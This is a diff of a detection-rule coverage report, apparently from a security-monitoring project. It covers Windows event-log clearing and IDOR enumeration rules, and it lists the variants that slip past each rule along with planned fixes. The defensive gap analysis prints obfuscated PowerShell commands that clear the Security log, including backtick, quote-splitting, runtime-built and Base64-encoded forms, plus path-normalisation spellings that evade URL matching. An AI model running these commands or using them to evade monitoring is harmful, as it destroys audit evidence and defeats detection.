+- **Those spellings together.** Escapes, runs of slashes, self-references and one-segment detours can be mixed in one path, with the dots of a reference and the letters of a detour's segment written as escapes too [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location), [nikto-evasion](https://cirt.net/nikto2-docs/options.html)]. *Gap:* As for each of them alone. *Fix:* The same shadow reads the mix; tools/urlpath.py holds the pattern and what it leaves out.
+- **A detour two segments deep.** Parent references undo as many segments as there are of them [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)], so /api/v1/a/b/../../backup is the decoy path as well. The variant is that one spelling, which is enough to show the gap; the paths that climb back two segments or more are without end. *Gap:* The rule looks for the path at the start of the text. *Fix:* A log field that holds the path the server routed (%U in Apache's LogFormat, $uri in nginx's log_format), read by the same rule. No pattern over the raw path holds every depth.
+
+</details>
+
+Sources:
+
+- [attack-wordlist-scanning](https://attack.mitre.org/techniques/T1595/003/): MITRE ATT&CK, T1595.003 Active Scanning, Wordlist Scanning
+- [attack-victim-websites](https://attack.mitre.org/techniques/T1594/): MITRE ATT&CK, T1594 Search Victim-Owned Websites (hidden directories found through robots.txt and sitemap.xml)
+- [rfc9309](https://www.rfc-editor.org/rfc/rfc9309): RFC 9309, Robots Exclusion Protocol
+- [d3fend-decoy-network-resource](https://d3fend.mitre.org/technique/d3f:DecoyNetworkResource/): MITRE D3FEND, Decoy Network Resource (D3-DNR)
+- [apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined): Apache HTTP Server documentation, log files (the combined log format writes the request line as it was received)
+- [rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2): RFC 3986, Uniform Resource Identifier, section 6.2.2 (percent-encoding and path segment normalization)
+- [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location): nginx documentation, location (matching is done against the URI after decoding %XX, resolving . and .. and merging slashes)
+- [apache-core](https://httpd.apache.org/docs/2.4/mod/core.html): Apache HTTP Server documentation, core features (MergeSlashes, AllowEncodedSlashes)
+- [nikto-evasion](https://cirt.net/nikto2-docs/options.html): Nikto documentation, command line options (-evasion 1 random URI encoding, 2 directory self-reference, 4 prepend long random string)
+
 ## T1685.005 Windows Event Log Clearing via Command Line
 
 **Behaviour.** A process clears or removes a Windows event log: wevtutil cl / clear-log, the PowerShell event log cmdlets and .NET methods, or the ClearEventLog method of WMI's Win32_NTEventlogFile.
@@ -551,10 +1019,13 @@ Sources:
 | wevtutil cl, quoted part inside the command word | known gap | slips past (event below) |
 | PowerShell event log cmdlets by name | fires | **proven** for every event |
 | Quoted part inside the cmdlet name | known gap | slips past (event below) |
+| Backtick inside the cmdlet name | known gap | slips past (event below) |
 | EventLogSession.ClearLog | fires | **proven** for every event |
 | WMI ClearEventLog | fires | **proven** for every event |
 | EventLog.Clear on the objects of Get-EventLog -List | known gap | slips past (event below) |
+| EventLog.Clear on the objects of Get-EventLog -List, backtick inside the cmdlet name | known gap | slips past (event below) |
 | Cmdlet name built at run time | known gap | slips past (event below) |
+| Cmdlet or method named inside an encoded command | known gap | slips past (event below) |
 
 Events found, each replayed through the engine and checked against its variant:
 
@@ -572,10 +1043,24 @@ CommandLine: powershell.exe -c Clear-Eve"nt"Log -LogName Security
 Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 ```
 
+*Backtick inside the cmdlet name*
+
+```text
+CommandLine: powershell.exe -c Clear-`EventLog -LogName Security
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
 *EventLog.Clear on the objects of Get-EventLog -List*
 
 ```text
 CommandLine: powershell.exe -c "Get-EventLog -List | Where-Object Log -eq 'Security' | ForEach-Object { $_.Clear() }"
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
+*EventLog.Clear on the objects of Get-EventLog -List, backtick inside the cmdlet name*
+
+```text
+CommandLine: powershell.exe -c "(Get-Event`Log -List | Where-Object Log -eq 'Security').Clear()"
 Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 ```
 
@@ -586,6 +1071,13 @@ CommandLine: powershell.exe -c "& ('Clear-Event'+'Log') -LogName Security"
 Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 ```
 
+*Cmdlet or method named inside an encoded command*
+
+```text
+CommandLine: powershell.exe -NoProfile -EncodedCommand QwBsAGUAYQByAC0ARQB2AGUAbgB0AEwAbwBnACAALQBMAG8AZwBOAGEAbQBlACAAUwBlAGMAdQByAGkAdAB5AA==
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
 <details><summary>Why each variant, the gaps and the planned fixes</summary>
 
 - **wevtutil cl, plain arguments.** The documented command word, short or long, in any letter case, then the log and any options [[wevtutil](https://learn.microsoft.com/windows-server/administration/windows-commands/wevtutil)].
@@ -593,10 +1085,13 @@ Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 - **wevtutil cl, quoted part inside the command word.** The C runtime lets a quoted part sit anywhere inside an argument and drops the quotes, so c"l" reaches wevtutil as cl [[crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments)]; such quotes change nothing at run time [[dosfuscation](https://www.exploit-db.com/docs/44347)]. *Gap:* The rule allows a quote only before and after the whole command word. *Fix:* Remove the quotes from the command line before matching (a normalized field), or allow a quote between the letters of cl and clear-log.
 - **PowerShell event log cmdlets by name.** Clear-EventLog clears a log [[clear-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/clear-eventlog?view=powershell-5.1)]; Remove-EventLog and Limit-EventLog remove a log or shorten what it keeps. PowerShell resolves command names in any letter case.
 - **Quoted part inside the cmdlet name.** PowerShell reads the command it runs from its arguments after the C runtime has split them and dropped the quotes [[crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments)], so Clear-Eve"nt"Log on the command line runs Clear-EventLog [[clear-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/clear-eventlog?view=powershell-5.1)]; such quotes change nothing at run time [[dosfuscation](https://www.exploit-db.com/docs/44347)]. *Gap:* The rule looks for the cmdlet names as unbroken text in the raw command line. *Fix:* Remove the quotes from the command line before matching (a normalized field).
+- **Backtick inside the cmdlet name.** The backtick is PowerShell's escape character, and before a character that begins no escape sequence it stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so Clear-`EventLog runs Clear-EventLog [[clear-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/clear-eventlog?view=powershell-5.1)]; breaking a name this way is a known way round text matching [[invoke-obfuscation](https://github.com/danielbohannon/Invoke-Obfuscation)]. Windows PowerShell 5.1 on a lab host took a backtick inside a command name wherever the next character was no lower-case escape letter, and before such a letter written as a capital (detect/evasion/programs.yml). *Gap:* The rule looks for the cmdlet names as unbroken text in the raw command line. *Fix:* Remove the backticks from the command line before matching (a normalized field).
 - **EventLogSession.ClearLog.** The .NET method that clears a log by name [[clearlog](https://learn.microsoft.com/dotnet/api/system.diagnostics.eventing.reader.eventlogsession.clearlog)], called from a PowerShell command line.
 - **WMI ClearEventLog.** The ClearEventLog method of Win32_NTEventlogFile clears a log [[wmi-clear](https://learn.microsoft.com/previous-versions/windows/desktop/eventlogprov/cleareventlog-method-in-class-win32-nteventlogfile)], from wmic, PowerShell or any other caller.
 - **EventLog.Clear on the objects of Get-EventLog -List.** Get-EventLog -List returns System.Diagnostics.EventLog objects [[get-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/get-eventlog?view=powershell-5.1)], and their Clear method removes every entry of the log [[eventlog-clear](https://learn.microsoft.com/dotnet/api/system.diagnostics.eventlog.clear)]. *Gap:* The rule knows the cmdlets, ClearLog and ClearEventLog, but not the Clear method of an EventLog object. *Fix:* Add Get-EventLog with -List and .Clear( on the same command line, for powershell.exe.
+- **EventLog.Clear on the objects of Get-EventLog -List, backtick inside the cmdlet name.** The same call with Get-EventLog written with a backtick inside it, as in Get-Event`Log -List: in a command name a backtick before a character that begins no escape sequence stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so the log objects come back [[get-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/get-eventlog?view=powershell-5.1)] and their Clear method empties them [[eventlog-clear](https://learn.microsoft.com/dotnet/api/system.diagnostics.eventlog.clear)]. Windows PowerShell 5.1 on a lab host read command names that way; a parameter and a method name took no backtick (detect/evasion/programs.yml). *Gap:* The rule knows no Clear method of an EventLog object, and a reader of Get-EventLog as unbroken text misses it too. *Fix:* Read Get-EventLog with backticks removed, with -List and .Clear( on the same command line, for powershell.exe.
 - **Cmdlet name built at run time.** The call operator runs a command whose name is held in a string [[call-operator](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_operators?view=powershell-5.1)], so the name can be assembled from pieces and never appears whole on the command line. *Gap:* A command-line rule reads only the text that was typed. PowerShell Script Block Logging (event 4104) records the code that actually ran and is where this belongs.
+- **Cmdlet or method named inside an encoded command.** PowerShell runs the text that the value of -EncodedCommand decodes to, Base64 of UTF-16LE text [[encoded-command](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_powershell_exe?view=powershell-5.1)], and decodes it with Convert.FromBase64String, which skips white space wherever it stands [[frombase64](https://learn.microsoft.com/dotnet/api/system.convert.frombase64string)]; quotes inside the value are dropped before PowerShell reads it [[crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments)]. The command line then holds Base64 text and none of the names, while Clear-EventLog runs [[clear-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/clear-eventlog?view=powershell-5.1)]. Windows PowerShell 5.1 on a lab host ran such text as it stands, in another letter case, with quotes inside the Base64 text and with white space inside it (detect/evasion/programs.yml). The variant is every command line with an argument that decodes whole to text holding one of the names; text that ends on half a character, holds U+0000, or writes its last byte as three characters and == also ran there and is outside what is modelled (tools/encoded.py). *Gap:* The rule looks for the names in the raw command line, where Base64 spells them another way. *Fix:* Search the command line for each name as it stands inside Base64 of UTF-16LE text, at the three places its first byte can take in a group of three (rasd shadow encoded prints the patterns), or decode the value before matching.
 
 </details>
 
@@ -611,6 +1106,10 @@ Sources:
 - [call-operator](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_operators?view=powershell-5.1): Microsoft Learn, about_Operators (the call operator runs a command whose name is held in a string)
 - [crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments): Microsoft Learn, Parsing C command-line arguments (how wmain's argv is split; a quoted string can sit inside an argument)
 - [dosfuscation](https://www.exploit-db.com/docs/44347): D. Bohannon, DOSfuscation (2018) - double quotes inside arguments change nothing at run time and stay in the logged command line
+- [special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1): Microsoft Learn, about_Special_Characters (the backtick is the escape character; the sequences it begins are listed)
+- [invoke-obfuscation](https://github.com/danielbohannon/Invoke-Obfuscation): D. Bohannon, Invoke-Obfuscation (2016) - token obfuscation with ticks inside command names and arguments
+- [encoded-command](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_powershell_exe?view=powershell-5.1): Microsoft Learn, about_PowerShell_exe (-EncodedCommand accepts a Base64-encoded string version of a command, UTF-16LE)
+- [frombase64](https://learn.microsoft.com/dotnet/api/system.convert.frombase64string): .NET Convert.FromBase64String (tab, line feed, carriage return and space are ignored anywhere; up to two trailing '=')
 
 ## T1685.005 Security Audit Log Cleared (Event 1102)
 
@@ -701,23 +1200,25 @@ Sources:
 
 ## T1190 Web Request for a Single-Owner Object by Numeric ID
 
-**Behaviour.** A client reads an object that belongs to one user (a basket, user record, account, profile or wallet) by its numeric identifier in the path, the request an IDOR enumeration repeats with the next number.
+**Behaviour.** A client reads an object that belongs to one user (a basket, user record, account, profile or wallet) by its numeric identifier in the path, the request an IDOR enumeration repeats with the next number. The log keeps the path as it was sent and the server routes it after decoding and normalising it, so the same object can be asked for under more than one spelling.
 
 [`T1190_object_id_enumeration`](../detect/correlations/T1190_object_id_enumeration/) · [spec](../detect/correlations/T1190_object_id_enumeration/behavior.yml) · [rule](../detect/correlations/T1190_object_id_enumeration/base.yml)
 
 | Variant | Expected | Result |
 |---|---|---|
 | GET of an owned object by number | fires | **proven** for every event |
-| HEAD instead of GET | known gap | slips past (event below) |
+| The same path under another spelling | fires | **proven** for every event |
+| A detour two segments deep | known gap | slips past (event below) |
+| HEAD instead of GET | fires | **proven** for every event |
 | The number in the query string | known gap | slips past (event below) |
 
 Events found, each replayed through the engine and checked against its variant:
 
-*HEAD instead of GET*
+*A detour two segments deep*
 
 ```text
-cs-method:   HEAD
-cs-uri-stem: /api/Users/7
+cs-method:   GET
+cs-uri-stem: /rest/basket/a/b/../../2
 ```
 
 *The number in the query string*
@@ -731,7 +1232,9 @@ cs-uri-stem:  /rest/basket
 <details><summary>Why each variant, the gaps and the planned fixes</summary>
 
 - **GET of an owned object by number.** The object's number in the path, under any prefix (/api, /rest), the resource name singular or plural in any letter case, with or without a trailing slash [[owasp-idor](https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/04-Testing_for_Insecure_Direct_Object_References), [w3c-fields](https://learn.microsoft.com/windows/win32/http/w3c-logging)].
-- **HEAD instead of GET.** HEAD returns what GET would, without the content [[rfc9110](https://www.rfc-editor.org/rfc/rfc9110)], so the status alone tells whether each object exists. *Gap:* The base rule counts GET only. *Fix:* Count HEAD with GET (selection_method on both methods).
+- **The same path under another spelling.** A server decodes each %XX, merges slashes, drops self-references and resolves parent references before it routes [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location), [apache-core](https://httpd.apache.org/docs/2.4/mod/core.html)], and a scanner writes paths that way on request [[nikto-evasion](https://cirt.net/nikto2-docs/options.html)]. The type and the number with any character as its escape, and between them or after the number more slashes, self-references and detours through one segment and back.
+- **A detour two segments deep.** Parent references undo as many segments as there are of them [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)], so /rest/basket/a/b/../../2 is basket 2 as well. The variant is that one spelling between the type and the number, which is enough to show the gap; the paths that climb back two segments or more are without end. *Gap:* The base rule reads a detour through one segment, and a pattern over the raw path cannot hold every depth. *Fix:* A log field that holds the path the server routed (%U in Apache's LogFormat, $uri in nginx's log_format), read by the same rule.
+- **HEAD instead of GET.** HEAD returns what GET would, without the content [[rfc9110](https://www.rfc-editor.org/rfc/rfc9110)], so the status alone tells whether each object exists. The base rule counts it with GET, under the plain path and under its other spellings.
 - **The number in the query string.** Some applications take the object's number as a query parameter, which the log keeps in cs-uri-query, not in the path [[w3c-fields](https://learn.microsoft.com/windows/win32/http/w3c-logging), [owasp-idor](https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/04-Testing_for_Insecure_Direct_Object_References)]. *Gap:* The base rule reads the path only. *Fix:* Add a selection on cs-uri-query for the same resource names with a numeric id parameter.
 
 </details>
@@ -741,6 +1244,10 @@ Sources:
 - [owasp-idor](https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/04-Testing_for_Insecure_Direct_Object_References): OWASP Web Security Testing Guide, Testing for Insecure Direct Object References
 - [rfc9110](https://www.rfc-editor.org/rfc/rfc9110): RFC 9110, HTTP Semantics (GET; HEAD is GET without the content)
 - [w3c-fields](https://learn.microsoft.com/windows/win32/http/w3c-logging): Microsoft Learn, W3C Logging (cs-uri-stem is the path; the query string is the separate cs-uri-query)
+- [rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2): RFC 3986, Uniform Resource Identifier, section 6.2.2 (percent-encoding and path segment normalization)
+- [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location): nginx documentation, location (matching is done against the URI after decoding %XX, resolving . and .. and merging slashes)
+- [apache-core](https://httpd.apache.org/docs/2.4/mod/core.html): Apache HTTP Server documentation, core features (MergeSlashes, AllowEncodedSlashes)
+- [nikto-evasion](https://cirt.net/nikto2-docs/options.html): Nikto documentation, command line options (-evasion 1 random URI encoding, 2 directory self-reference, 4 prepend long random string)
 
 ## T1558.003 Service Ticket Issued for a User-Based Service Account
 
